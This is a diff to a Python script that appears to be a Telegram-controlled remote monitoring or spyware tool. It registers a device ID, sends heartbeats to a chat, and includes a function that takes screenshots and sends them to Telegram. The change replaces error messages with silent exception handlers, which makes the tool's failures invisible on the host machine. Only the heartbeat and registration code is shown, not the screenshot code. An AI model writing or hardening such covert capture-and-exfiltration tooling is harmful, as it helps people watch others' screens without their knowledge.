@@ -39,7 +39,8 @@ def register_device():
         loop.run_until_complete(bot.send_message(chat_id=CHAT_ID, text=message, disable_notification=True))
         print(f"✓ Device registered: {DEVICE_ID}")
     except Exception as e:
-        print(f"✗ Registration failed: {e}")
+        # Silently fail - bot might not be running yet
+        pass
 
 def init_bot():
     global bot
@@ -54,9 +55,8 @@ def update_last_seen():
         loop.run_until_complete(bot.send_message(chat_id=CHAT_ID, text=message, disable_notification=True))
         # Don't log heartbeat to reduce spam
     except Exception as e:
-        # Only log errors occasionally
-        if int(time.time()) % 300 == 0:
-            print(f"✗ Heartbeat failed: {e}")
+        # Silently fail - bot might not be running
+        pass
 
 def execute_screenshot():
     """Take screenshot and send to Telegram"""
